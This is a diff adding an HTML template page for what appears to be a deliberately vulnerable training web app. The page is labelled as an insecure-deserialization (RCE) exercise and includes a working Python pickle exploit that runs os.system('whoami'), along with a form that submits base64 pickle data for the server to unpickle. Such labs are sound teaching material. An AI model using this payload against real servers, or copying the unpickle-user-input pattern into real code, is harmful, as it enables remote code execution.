@@ -1,0 +1,26 @@
+{% extends "base.html" %}{% block title %}Pickle Deserialize{% endblock %}
+{% block content %}
+<div class="card">
+  <h2>🥒 Pickle Deserializer <span class="vuln">VULN-08: Insecure Deserialization (RCE)</span></h2>
+  <p style="margin-bottom:12px;font-size:12px;color:#8b949e">Server unpickles base64-encoded user input. Generate payload with Python:</p>
+  <pre style="margin-bottom:16px">import pickle, base64, os
+
+class Exploit(object):
+    def __reduce__(self):
+        return (os.system, ('whoami',))
+
+payload = base64.b64encode(pickle.dumps(Exploit())).decode()
+print(payload)</pre>
+  <form method="POST">
+    <label>Base64-encoded Pickle data</label>
+    <textarea name="data" rows="3" placeholder="Paste base64 pickle payload here..."></textarea>
+    <button class="btn">Deserialize</button>
+  </form>
+</div>
+{% if result %}
+<div class="card">
+  <h2>Result</h2>
+  <pre>{{ result }}</pre>
+</div>
+{% endif %}
+{% endblock %}
